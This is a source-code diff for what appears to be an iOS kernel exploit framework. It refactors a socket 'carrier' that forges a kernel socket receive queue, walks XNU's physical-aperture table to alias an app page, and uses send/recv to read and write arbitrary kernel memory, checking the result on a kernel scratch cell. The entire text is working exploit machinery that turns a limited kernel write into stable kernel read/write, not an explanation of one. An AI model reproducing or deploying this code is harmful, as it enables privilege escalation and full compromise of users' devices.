@@ -82,12 +82,21 @@ static void socket_set_range(KRWSocketMessageHeader* message, uint64_t address, 
     __sync_synchronize();
 }
 
+static ssize_t socket_read_range(KRWSocketMessageHeader* message, int fd, uint64_t address, void* output, uint32_t size, int flags) {
+    socket_set_range(message, address, size, (int32_t)size);
+    return recv(fd, output, size, flags);
+}
+
+static ssize_t socket_write_range(KRWSocketMessageHeader* message, int fd, uint64_t address, const void* input, uint32_t size, int flags) {
+    socket_set_range(message, address, size, 0);
+    return send(fd, input, size, flags);
+}
+
 static BOOL socket_restore_queue(KRWSocketMessageHeader* message, const int fds[2], uint64_t socket, const uint64_t saved[6], int flags) {
     uint64_t final[6];
     memcpy(final, saved, sizeof(final));
     final[0] = (saved[0] & UINT64_C(0xffffffff00000000)) | (uint32_t)(0U - (uint32_t)sizeof(final));
-    socket_set_range(message, socket + kSocketReceiveQueueOffset, sizeof(final), 0);
-    if (send(fds[0], final, sizeof(final), flags) != sizeof(final)) return NO;
+    if (socket_write_range(message, fds[0], socket + kSocketReceiveQueueOffset, final, sizeof(final), flags) != sizeof(final)) return NO;
     uint8_t unused = 0;
     return recv(fds[1], &unused, 1, MSG_DONTWAIT) == -1 && (errno == EAGAIN || errno == EWOULDBLOCK);
 }
@@ -99,6 +108,16 @@ typedef struct {
     uint64_t virtualStart;
     uint64_t pageCount;
 } KRWPAPTRange;
+
+// This is one view of XNU's physical-aperture table. Each cached range maps
+// `pageCount` 16 KiB physical pages to kernel virtual byte addresses. XNU owns
+// the table. Socket setup owns this cache only while it maps the app page.
+typedef struct {
+    uint32_t vaBits;
+    uint64_t table;
+    unsigned rangeCount;
+    KRWPAPTRange ranges[64];
+} KRWPAPTMap;
 
 // Socket setup owns these app resources until the queue is either published
 // to KRWContext or restored. Kernel addresses are byte addresses. setupWrites
@@ -121,6 +140,76 @@ typedef struct {
 typedef BOOL (^KRWSocketFail)(NSString* message);
 typedef BOOL (^KRWSocketReadWord)(uint64_t address, uint64_t* value, NSString* label);
 typedef BOOL (^KRWSocketReadPointer)(uint64_t address, uint64_t* value, NSString* label);
+
+// Return 1 when this range contains `physical`, 0 when it does not, and -1
+// when the kernel table is malformed or cannot be read.
+static NSInteger socket_try_aperture_range(KRWPAPTMap* map, unsigned index, uint64_t physical, uint64_t* alias, KRWSocketReadWord readWord, KRWSocketFail fail) {
+    const uint64_t pageSize = kSocketPageSize;
+    KRWPAPTRange* range = &map->ranges[index];
+    uint64_t entry = 0, lastField = 0;
+    if (__builtin_add_overflow(map->table, (uint64_t)index * 24, &entry) || __builtin_add_overflow(entry, 16, &lastField) || !socket_pointer_is_valid(entry, map->vaBits) ||
+        !socket_pointer_is_valid(lastField, map->vaBits)) {
+        fail(@"physical-aperture table entry is invalid");
+        return -1;
+    }
+    if (!range->pageCount) {
+        uint64_t count = 0;
+        if (!readWord(entry, &range->physicalStart, @"physical-aperture range start") || !readWord(lastField, &count, @"physical-aperture page count")) return -1;
+        if (count > UINT32_MAX) {
+            fail(@"physical-aperture page count does not fit");
+            return -1;
+        }
+        range->pageCount = (uint32_t)count;
+    }
+
+    uint64_t span = 0, physicalEnd = 0;
+    if (!range->physicalStart || (range->physicalStart & (pageSize - 1)) || !range->pageCount || range->pageCount > 0x100000 || __builtin_mul_overflow(range->pageCount, pageSize, &span) ||
+        __builtin_add_overflow(range->physicalStart, span, &physicalEnd)) {
+        fail(@"physical-aperture range bounds are invalid");
+        return -1;
+    }
+    if (physical < range->physicalStart || physical >= physicalEnd) return 0;
+
+    if (!range->virtualStart) {
+        uint64_t raw = 0;
+        if (!readWord(entry + 8, &raw, @"physical-aperture mapped start")) return -1;
+        range->virtualStart = socket_mapping_pointer(raw, map->vaBits);
+        if (!socket_mapping_pointer_is_valid(range->virtualStart, map->vaBits)) {
+            fail(@"physical-aperture mapped start is invalid");
+            return -1;
+        }
+    }
+
+    uint64_t virtualEnd = 0, mapped = 0;
+    if ((range->virtualStart & (pageSize - 1)) || __builtin_add_overflow(range->virtualStart, span, &virtualEnd) ||
+        __builtin_add_overflow(range->virtualStart, physical - range->physicalStart, &mapped) || !socket_mapping_pointer_is_valid(mapped, map->vaBits) ||
+        !socket_mapping_pointer_is_valid(virtualEnd - 1, map->vaBits)) {
+        fail(@"physical-aperture mapped range is invalid");
+        return -1;
+    }
+    *alias = mapped;
+    return 1;
+}
+
+static BOOL socket_map_physical_page(const KRWKernelLayout* layout, uint64_t slide, KRWPAPTMap* map, uint64_t physical, uint64_t* alias, KRWSocketReadWord readWord, KRWSocketReadPointer readPointer,
+                                     KRWSocketFail fail) {
+    if (!physical || (physical & (kSocketPageSize - 1))) return fail(@"physical-aperture target is not a 16 KiB page");
+    NSInteger found = socket_try_aperture_range(map, 0, physical, alias, readWord, fail);
+    if (found != 0) return found > 0;
+    if (!map->rangeCount) {
+        uint64_t countPointer = 0, count = 0;
+        if (!readPointer(layout->socketApertureCountPointer + slide, &countPointer, @"physical-aperture range count") || !readWord(countPointer, &count, @"physical-aperture live range count")) {
+            return NO;
+        }
+        if (!count || count > 64) return fail(@"physical-aperture range count is invalid");
+        map->rangeCount = (unsigned)count;
+    }
+    for (unsigned index = 1; index < map->rangeCount; ++index) {
+        found = socket_try_aperture_range(map, index, physical, alias, readWord, fail);
+        if (found != 0) return found > 0;
+    }
+    return fail(@"physical page is absent from aperture ranges");
+}
 
 static BOOL socket_open_resources(KRWSocketSetup* setup, KRWSocketFail fail) {
     if (socketpair(AF_UNIX, SOCK_STREAM, 0, setup->fds) != 0) {
@@ -228,78 +317,7 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
     uint64_t paptTable = 0;
     if (!readPointer(layout->socketApertureTablePointer + slide, &paptTable, @"physical-aperture table")) return NO;
 
-    KRWPAPTRange ranges[64] = {0};
-    KRWPAPTRange* rangeCache = ranges;
-    __block unsigned rangeCount = 0;
-    NSInteger (^tryRange)(unsigned, uint64_t, uint64_t*) = ^NSInteger(unsigned rangeIndex, uint64_t physical, uint64_t* alias) {
-      KRWPAPTRange* range = &rangeCache[rangeIndex];
-      uint64_t entry = 0;
-      uint64_t lastField = 0;
-      if (__builtin_add_overflow(paptTable, (uint64_t)rangeIndex * 24, &entry) || __builtin_add_overflow(entry, 16, &lastField) || !socket_pointer_is_valid(entry, setup->vaBits) ||
-          !socket_pointer_is_valid(lastField, setup->vaBits)) {
-          fail(@"physical-aperture table entry is invalid");
-          return -1;
-      }
-      if (!range->pageCount) {
-          uint64_t countWord = 0;
-          if (!readWord(entry, &range->physicalStart, @"physical-aperture range start") || !readWord(lastField, &countWord, @"physical-aperture page count")) return -1;
-          if (countWord > UINT32_MAX) {
-              fail(@"physical-aperture page count does not fit");
-              return -1;
-          }
-          range->pageCount = (uint32_t)countWord;
-      }
-
-      uint64_t span = 0;
-      uint64_t physicalEnd = 0;
-      if (!range->physicalStart || (range->physicalStart & pageMask) != 0 || range->pageCount == 0 || range->pageCount > 0x100000 || __builtin_mul_overflow(range->pageCount, kSocketPageSize, &span) ||
-          __builtin_add_overflow(range->physicalStart, span, &physicalEnd)) {
-          fail(@"physical-aperture range bounds are invalid");
-          return -1;
-      }
-      if (physical < range->physicalStart || physical >= physicalEnd) return 0;
-
-      if (!range->virtualStart) {
-          uint64_t rawVirtualStart = 0;
-          if (!readWord(entry + 8, &rawVirtualStart, @"physical-aperture mapped start")) return -1;
-          range->virtualStart = socket_mapping_pointer(rawVirtualStart, setup->vaBits);
-          if (!socket_mapping_pointer_is_valid(range->virtualStart, setup->vaBits)) {
-              fail(@"physical-aperture mapped start is invalid");
-              return -1;
-          }
-      }
-
-      uint64_t mapped = 0;
-      uint64_t virtualEnd = 0;
-      if ((range->virtualStart & pageMask) != 0 || __builtin_add_overflow(range->virtualStart, span, &virtualEnd) ||
-          __builtin_add_overflow(range->virtualStart, physical - range->physicalStart, &mapped) || !socket_mapping_pointer_is_valid(mapped, setup->vaBits) ||
-          !socket_mapping_pointer_is_valid(virtualEnd - 1, setup->vaBits)) {
-          fail(@"physical-aperture mapped range is invalid");
-          return -1;
-      }
-      *alias = mapped;
-      return 1;
-    };
-
-    BOOL (^mapPhysical)(uint64_t, uint64_t*) = ^BOOL(uint64_t physical, uint64_t* alias) {
-      if (!physical || (physical & pageMask) != 0) return fail(@"physical-aperture target is not a 16 KiB page");
-      NSInteger found = tryRange(0, physical, alias);
-      if (found != 0) return found > 0;
-      if (!rangeCount) {
-          uint64_t countPointer = 0;
-          uint64_t countWord = 0;
-          if (!readPointer(layout->socketApertureCountPointer + slide, &countPointer, @"physical-aperture range count") || !readWord(countPointer, &countWord, @"physical-aperture live range count")) {
-              return NO;
-          }
-          if (countWord == 0 || countWord > 64) return fail(@"physical-aperture range count is invalid");
-          rangeCount = (unsigned)countWord;
-      }
-      for (unsigned rangeIndex = 1; rangeIndex < rangeCount; ++rangeIndex) {
-          found = tryRange(rangeIndex, physical, alias);
-          if (found != 0) return found > 0;
-      }
-      return fail(@"physical page is absent from aperture ranges");
-    };
+    KRWPAPTMap aperture = {.vaBits = setup->vaBits, .table = paptTable};
 
     uint64_t table = rootVA;
     uint64_t leaf = 0;
@@ -307,10 +325,10 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
         uint64_t tableIndex = ((uintptr_t)setup->page >> shifts[level]) & indexMasks[level];
         if (!readWord(table + tableIndex * sizeof(uint64_t), &leaf, @"app page-table entry")) return NO;
         if ((leaf & 3) != 3) return fail(@"app page-table entry is invalid");
-        if (level < 2 && !mapPhysical(leaf & tableMask, &table)) return NO;
+        if (level < 2 && !socket_map_physical_page(layout, slide, &aperture, leaf & tableMask, &table, readWord, readPointer, fail)) return NO;
     }
 
-    if (!mapPhysical(leaf & tableMask, pageAlias)) return NO;
+    if (!socket_map_physical_page(layout, slide, &aperture, leaf & tableMask, pageAlias, readWord, readPointer, fail)) return NO;
     uint64_t observed = 0;
     if (!readWord(*pageAlias + kSocketMarkerOffset, &observed, @"shared-page marker")) return NO;
     return observed == kSocketOriginalMarker ? YES : fail(@"shared-page alias marker did not match");
@@ -342,7 +360,6 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     message->flags = 1;  // M_EXT: data has a separate extent.
     message->extentReference = setup->pageAlias + kSocketExtentReferenceOffset;
     socket_set_range(message, setup->kernelSocket + kSocketReceiveQueueOffset, sizeof(setup->savedQueue), 0);
-
     // ANE changes only the tail. The next send installs all six queue words.
     setup->setupWrites |= 1U << 4;
     if (![context write64MaxAtAddress:setup->kernelSocket + kSocketReceiveTailOffset value:setup->pageAlias + kSocketMessageOffset loadResult:NULL]) {
@@ -353,28 +370,25 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     memcpy(installQueue, setup->savedQueue, sizeof(installQueue));
     for (unsigned link = 3; link < 6; ++link) installQueue[link] = setup->pageAlias + kSocketMessageOffset;
     setup->setupWrites = 0x3f;
-    if (send(setup->fds[0], installQueue, sizeof(installQueue), MSG_DONTWAIT) != sizeof(installQueue)) {
+    if (socket_write_range(message, setup->fds[0], setup->kernelSocket + kSocketReceiveQueueOffset, installQueue, sizeof(installQueue), MSG_DONTWAIT) != sizeof(installQueue)) {
         return fail(@"socket did not install the complete receive queue");
     }
 
     // Normalize the first 48-byte append to the steady eight-byte count.
-    socket_set_range(message, setup->kernelSocket + kSocketReceiveQueueOffset, 8, 0);
-    if (send(setup->fds[0], &setup->savedQueue[0], 8, MSG_DONTWAIT) != 8) {
+    if (socket_write_range(message, setup->fds[0], setup->kernelSocket + kSocketReceiveQueueOffset, setup->savedQueue, 8, MSG_DONTWAIT) != 8) {
         return fail(@"socket did not set its eight-byte receive count");
     }
 
     uint64_t* marker = (uint64_t*)((uint8_t*)setup->page + kSocketMarkerOffset);
     uint64_t value = 0;
-    socket_set_range(message, setup->pageAlias + kSocketMarkerOffset, 8, 8);
-    if (recv(setup->fds[1], &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != kSocketOriginalMarker) {
+    const uint64_t markerAddress = setup->pageAlias + kSocketMarkerOffset;
+    if (socket_read_range(message, setup->fds[1], markerAddress, &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != kSocketOriginalMarker) {
         return fail([NSString stringWithFormat:@"socket carrier read failed errno=%d value=%@", errno, krw_hex(value)]);
     }
-    socket_set_range(message, setup->pageAlias + kSocketMarkerOffset, 8, 0);
-    if (send(setup->fds[0], &kSocketChangedMarker, sizeof(kSocketChangedMarker), 0) != sizeof(kSocketChangedMarker) || *marker != kSocketChangedMarker) {
+    if (socket_write_range(message, setup->fds[0], markerAddress, &kSocketChangedMarker, sizeof(kSocketChangedMarker), 0) != sizeof(kSocketChangedMarker) || *marker != kSocketChangedMarker) {
         return fail(@"socket carrier did not write the app page");
     }
-    socket_set_range(message, setup->pageAlias + kSocketMarkerOffset, 8, 0);
-    if (send(setup->fds[0], &kSocketOriginalMarker, sizeof(kSocketOriginalMarker), 0) != sizeof(kSocketOriginalMarker) || *marker != kSocketOriginalMarker) {
+    if (socket_write_range(message, setup->fds[0], markerAddress, &kSocketOriginalMarker, sizeof(kSocketOriginalMarker), 0) != sizeof(kSocketOriginalMarker) || *marker != kSocketOriginalMarker) {
         return fail(@"socket carrier did not restore the app page");
     }
 
@@ -383,39 +397,32 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     if (!setup->scratchAddress || !krw_is_kernel_address(setup->scratchAddress) || (setup->scratchAddress & 7) != 0) {
         return fail(@"reversible kernel scratch cell is unavailable");
     }
-    socket_set_range(message, setup->scratchAddress, 8, 8);
-    if (recv(setup->fds[1], &setup->scratchBaseline, sizeof(setup->scratchBaseline), MSG_PEEK | MSG_DONTWAIT) != sizeof(setup->scratchBaseline)) {
+    if (socket_read_range(message, setup->fds[1], setup->scratchAddress, &setup->scratchBaseline, sizeof(setup->scratchBaseline), MSG_PEEK | MSG_DONTWAIT) != sizeof(setup->scratchBaseline)) {
         return fail(@"socket carrier did not read kernel scratch");
     }
 
     uint64_t scratchChanged = setup->scratchBaseline ^ UINT64_C(0x0101010101010101);
     setup->scratchNeedsRestore = YES;
-    socket_set_range(message, setup->scratchAddress, 8, 0);
-    if (send(setup->fds[0], &scratchChanged, sizeof(scratchChanged), MSG_DONTWAIT) != sizeof(scratchChanged)) {
+    if (socket_write_range(message, setup->fds[0], setup->scratchAddress, &scratchChanged, sizeof(scratchChanged), MSG_DONTWAIT) != sizeof(scratchChanged)) {
         return fail(@"socket carrier did not write kernel scratch");
     }
-    socket_set_range(message, setup->scratchAddress, 8, 8);
     value = 0;
-    if (recv(setup->fds[1], &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != scratchChanged) {
+    if (socket_read_range(message, setup->fds[1], setup->scratchAddress, &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != scratchChanged) {
         return fail(@"socket carrier kernel write did not read back");
     }
-    socket_set_range(message, setup->scratchAddress, 8, 0);
-    if (send(setup->fds[0], &setup->scratchBaseline, sizeof(setup->scratchBaseline), MSG_DONTWAIT) != sizeof(setup->scratchBaseline)) {
+    if (socket_write_range(message, setup->fds[0], setup->scratchAddress, &setup->scratchBaseline, sizeof(setup->scratchBaseline), MSG_DONTWAIT) != sizeof(setup->scratchBaseline)) {
         return fail(@"socket carrier did not restore kernel scratch");
     }
-    socket_set_range(message, setup->scratchAddress, 8, 8);
     value = 0;
-    if (recv(setup->fds[1], &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != setup->scratchBaseline) {
+    if (socket_read_range(message, setup->fds[1], setup->scratchAddress, &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != setup->scratchBaseline) {
         return fail(@"socket carrier kernel restore did not read back");
     }
     setup->scratchNeedsRestore = NO;
 
     // Public writes require a steady eight-byte receive count.
-    socket_set_range(message, setup->kernelSocket + kSocketReceiveQueueOffset, 8, 0);
-    if (send(setup->fds[0], &setup->savedQueue[0], 8, MSG_DONTWAIT) != 8) return fail(@"socket carrier count normalization failed");
-    socket_set_range(message, setup->pageAlias + kSocketMarkerOffset, 8, 8);
+    if (socket_write_range(message, setup->fds[0], setup->kernelSocket + kSocketReceiveQueueOffset, setup->savedQueue, 8, MSG_DONTWAIT) != 8) return fail(@"socket carrier count normalization failed");
     value = 0;
-    if (recv(setup->fds[1], &value, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || value != kSocketOriginalMarker) {
+    if (socket_read_range(message, setup->fds[1], markerAddress, &value, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || value != kSocketOriginalMarker) {
         return fail(@"socket carrier normalization read failed");
     }
     return YES;
@@ -519,11 +526,10 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 
         if (setup.scratchNeedsRestore && setup.setupWrites == 0x3f && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
             KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)setup.page + kSocketMessageOffset);
-            socket_set_range(message, setup.scratchAddress, 8, 0);
-            if (send(setup.fds[0], &setup.scratchBaseline, 8, MSG_DONTWAIT) == 8) {
-                socket_set_range(message, setup.scratchAddress, 8, 8);
+            if (socket_write_range(message, setup.fds[0], setup.scratchAddress, &setup.scratchBaseline, 8, MSG_DONTWAIT) == 8) {
                 uint64_t observedScratch = 0;
-                setup.scratchNeedsRestore = recv(setup.fds[1], &observedScratch, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || observedScratch != setup.scratchBaseline;
+                setup.scratchNeedsRestore =
+                    socket_read_range(message, setup.fds[1], setup.scratchAddress, &observedScratch, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || observedScratch != setup.scratchBaseline;
             }
         }
         if (setup.scratchNeedsRestore) failure = failure ?: @"socket carrier scratch restore failed";
@@ -574,11 +580,10 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 }
 
 - (BOOL)socketCarrierReadAtAddress:(uint64_t)address output:(void*)output size:(size_t)size {
-    if (!_socket.active || !_socket.aneStopped || _socket.faulted || _socket.queueRestored || !output || size == 0) {
+    if (![self isStableSocketCarrierActive] || !output || size == 0) {
         return [self fail:@"stable socket read has no ready carrier"];
     }
-    uint64_t end = 0;
-    if (!krw_is_kernel_address(address) || __builtin_add_overflow(address, (uint64_t)size - 1, &end) || !krw_is_kernel_address(end)) {
+    if (!krw_is_kernel_range(address, size)) {
         return [self fail:@"stable socket read range is invalid"];
     }
     KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + kSocketMessageOffset);
@@ -589,8 +594,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
         // Copy at most eight bytes without crossing a 16 KiB page.
         size_t pageLeft = kSocketPageSize - (cursor & (kSocketPageSize - 1));
         size_t amount = MIN(remaining, MIN((size_t)8, pageLeft));
-        socket_set_range(message, cursor, (uint32_t)amount, (int32_t)amount);
-        ssize_t copied = recv(_socket.fds[1], destination, amount, MSG_PEEK | MSG_DONTWAIT);
+        ssize_t copied = socket_read_range(message, _socket.fds[1], cursor, destination, (uint32_t)amount, MSG_PEEK | MSG_DONTWAIT);
         if (copied != (ssize_t)amount) {
             return [self fail:[NSString stringWithFormat:@"stable socket read copied %zd of %zu bytes at %@ errno=%d", copied, amount, krw_hex(cursor), errno]];
         }
@@ -602,15 +606,13 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 }
 
 - (BOOL)socketCarrierStoreChunkAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size {
-    if (!_socket.active || !input || size == 0 || size > 8) {
+    if (![self isStableSocketCarrierActive] || !input || size == 0 || size > 8 || !krw_is_kernel_range(address, size)) {
         return [self fail:@"stable socket store has an invalid chunk"];
     }
     KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + kSocketMessageOffset);
-    socket_set_range(message, address, (uint32_t)size, 0);
-    ssize_t written = send(_socket.fds[0], input, size, MSG_DONTWAIT);
+    ssize_t written = socket_write_range(message, _socket.fds[0], address, input, (uint32_t)size, MSG_DONTWAIT);
     // Each append raises the count; the second send restores it to eight.
-    socket_set_range(message, _socket.kernelSocket + kSocketReceiveQueueOffset, 8, 0);
-    ssize_t normalized = send(_socket.fds[0], &_socket.savedQueue[0], 8, MSG_DONTWAIT);
+    ssize_t normalized = socket_write_range(message, _socket.fds[0], _socket.kernelSocket + kSocketReceiveQueueOffset, _socket.savedQueue, 8, MSG_DONTWAIT);
     if (written != (ssize_t)size || normalized != 8) {
         return [self fail:[NSString stringWithFormat:@"stable socket store copied %zd of %zu bytes, count reset %zd of 8 at %@ errno=%d", written, size, normalized, krw_hex(address), errno]];
     }
@@ -618,7 +620,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 }
 
 - (BOOL)socketCarrierWriteAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size {
-    if (!_socket.active || !_socket.aneStopped || _socket.faulted || _socket.queueRestored || !input || size != sizeof(uint64_t) || (address & 7)) {
+    if (![self isStableSocketCarrierActive] || !input || size != sizeof(uint64_t) || (address & 7)) {
         return [self fail:@"stable socket write requires one aligned 64-bit word"];
     }
     uint64_t baseline = 0;
